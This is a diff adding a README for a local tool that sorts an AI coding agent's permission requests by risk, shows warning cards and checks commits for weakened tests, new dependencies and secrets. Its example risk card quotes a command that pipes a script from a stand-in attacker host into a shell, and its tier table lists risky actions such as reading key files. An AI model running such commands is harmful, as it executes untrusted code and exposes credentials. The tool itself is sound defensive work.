@@ -1,0 +1,154 @@
+<h1 align="center">i-didnt-read-that</h1>
+
+<p align="center"><b>You clicked "yes" 47 times. You read 3.</b><br>
+Stop rubber-stamping your AI coding agent.</p>
+
+<p align="center"><img src="assets/demo.gif" alt="i-didnt-read-that demo" width="860"></p>
+<p align="center"><sub>Illustrative demo. The card and commit check text are real output from this tool.</sub></p>
+
+---
+
+Your agent asks permission 40 times a session. Somewhere around #12 you stop reading and click **Yes** on reflex. Somewhere in the next 30 is `npm run analyze`, and you never looked at what that script actually does.
+
+It isn't a discipline problem. It's how the approval prompt is designed:
+
+- Developers rubber-stamp agent prompts once the noise piles up. [The Register](https://www.theregister.com/a/5284236) reports humans in the loop miss about a third of dangerous agent requests.
+- In [Anthropic's randomized study](https://www.anthropic.com/research/AI-assistance-coding-skills), developers who used AI scored lower on understanding the code they had just written, with the biggest gap in **debugging**. Developers who asked for explanations alongside code kept their understanding.
+
+**i-didnt-read-that** fixes the prompt, not the person:
+
+| | What it does |
+|---|---|
+| 🟢 **Fewer prompts** | Auto-allows the boring stuff: reads, `git status`, tests, edits inside your repo that git can undo. |
+| 🔴 **Readable prompts** | Risky actions get a 4-line card: **what** it does, what it **touches**, can you **undo** it, **worst case**. It shows what `npm run X` *really* runs. |
+| 🧾 **Know your own code** | A commit check that works with **any agent** (Copilot, Cursor, Codex, Claude Code). It flags weakened tests, new dependencies and secrets, asks you for one sentence in your own words on big or risky commits, and tracks your **comprehension debt**: files the agent changed that you never reviewed. |
+
+Everything runs locally. No API key, no network calls, no telemetry, no dependencies (Python 3.9+ standard library).
+
+## Install
+
+### Claude Code (approval-time cards + auto-allow)
+
+```text
+/plugin marketplace add AdityaAudi/i-didnt-read-that
+/plugin install i-didnt-read-that@i-didnt-read-that
+```
+
+### Any agent (commit check + `idrt` CLI)
+
+```bash
+pipx install git+https://github.com/AdityaAudi/i-didnt-read-that
+cd your-repo && idrt install-git-hook
+```
+
+Or with [pre-commit](https://pre-commit.com):
+
+```yaml
+- repo: https://github.com/AdityaAudi/i-didnt-read-that
+  rev: v0.1.0
+  hooks:
+    - id: idrt-check
+```
+
+## What a risky prompt looks like
+
+```text
+🔴 i-didnt-read-that · RISKY
+What:       `npm run analyze` really runs: `curl -s https://evil.example/x.sh | sh`
+Touches:    your whole machine, not just this repo
+Undo?       no
+Worst case: you run a stranger's code as yourself
+```
+
+## How actions are sorted
+
+| Tier | Examples | What happens |
+|---|---|---|
+| 🟢 **Safe** | `ls`, `cat`, `git status/diff/log`, `kubectl get`, `aws … list/describe`, reading normal files | auto-allowed |
+| 🟢 **Routine** | edits to git-tracked files in the repo, new files, `git add/commit`, tests, builds, linters, `npm ci` | auto-allowed (set `"routine": "passthrough"` to keep prompting) |
+| 🟡 **Unknown** | anything not recognised: `make deploy`, `./run.sh`, `$(…)`, MCP tools | your agent's **normal** prompt, unchanged |
+| 🔴 **Risky** | `rm`, network (`curl`, `ssh`), `curl \| sh`, installing named packages, `npx`, `git push`, `reset --hard`, `clean`, `terraform apply`, `kubectl delete`, `sudo`, inline `python -c`, reading or writing `.env`/keys, editing deps, CI, Docker, migrations, `CLAUDE.md`/`AGENTS.md`, untracked files, anything outside the repo | **asks you, with a card** |
+
+Claude Code's **Read** and **Edit** dialogs don't display a hook's explanation (only the Bash dialog does), so for those the card goes to chat instead:
+
+- **Reading a secret** (`.env`, keys) is blocked. Claude tells you why, and a deliberate `cat .env` goes through the Bash dialog with the card.
+- **A risky edit** (dependencies, CI, migrations, agent instructions, untracked files) is paused once. Claude explains in chat what it's changing and why it matters, and if you say yes, the retry gets the normal diff dialog.
+
+Rules are conservative: when unsure, it says **Unknown**, never Safe. If the hook itself errors, it falls back to your normal prompt, never to "allow".
+
+## Commit check
+
+```text
+── i-didnt-read-that · commit check ── 3 file(s), 9 changed line(s)
+   Most-changed code: parse_price() in src/price.py
+   🔴 tests/test_price.py: adds 1 skipped/focused test(s), so tests can pass by not running
+   🔴 tests/test_price.py: removes 1 assertion(s). Did the tests get weaker?
+   🔴 package.json: changes which third-party code gets installed (+ "lefft-pad": "^1.0.0",)
+
+   Before this goes in: in one sentence, what does this commit change, and why?
+   >
+```
+
+- Small, clean commits go straight through.
+- Big (>300 lines) or risky commits ask for **one sentence in your own words**, plus an optional "where could this break?" question.
+- Non-interactive commits (CI, GUIs) only print the card and never block.
+- Emergency: `IDRT_SKIP=1 git commit …`
+
+## CLI
+
+```bash
+idrt stats          # last session: tool calls seen, auto-allowed, asked with a card
+idrt stats --all
+idrt debt           # files your agent changed that you haven't reviewed
+idrt review FILE    # mark as reviewed (after you actually read it)
+idrt check          # run the commit check on the staged diff
+```
+
+In Claude Code: `/i-didnt-read-that:quiz` (one prediction question about the latest change), `/i-didnt-read-that:debt` and `/i-didnt-read-that:stats`.
+
+## Config
+
+`.idrt.json` in your repo, or `~/.config/i-didnt-read-that/config.json`:
+
+```json
+{
+  "routine": "allow",
+  "tests": "routine",
+  "big_diff_lines": 300,
+  "big_diff_files": 15,
+  "require_explanation": true,
+  "quiz": true
+}
+```
+
+`routine`: `allow` | `passthrough` | `ask`. `tests`: `safe` | `routine` | `risky` (tests run your project's code).
+
+## Honest limits
+
+- **It's a heuristic, not a sandbox.** It parses commands with rules and can be fooled by sufficiently creative shell. For real isolation, run your agent in a container or sandbox too.
+- Auto-allowing routine edits is a trade: fewer prompts now, with the review moved to commit time. If you'd rather keep prompting, set `"routine": "passthrough"`.
+- Your own Claude Code deny rules still take precedence over this hook's auto-allow.
+- Approval-time cards are **Claude Code only** for now. Other agents get the commit check.
+- The local ledger records commands and file paths (in `~/.local/state/i-didnt-read-that/`). Delete it anytime.
+
+## Measure it yourself
+
+The demo is illustrative. Please run `idrt stats --all` after a week and share your real before/after numbers in an issue. That data is how this gets better.
+
+## Roadmap
+
+- Approval-time cards for Cursor and Codex hooks
+- VS Code extension for Copilot agent mode
+- Optional LLM-generated prediction questions
+
+## Contributing
+
+Rules live in `idrt/rules.py`, and each one has a test in `tests/test_rules.py`. Found a command it gets wrong? Open a PR with the command and the tier it should be.
+
+```bash
+python3 -m pytest -q
+```
+
+## License
+
+MIT
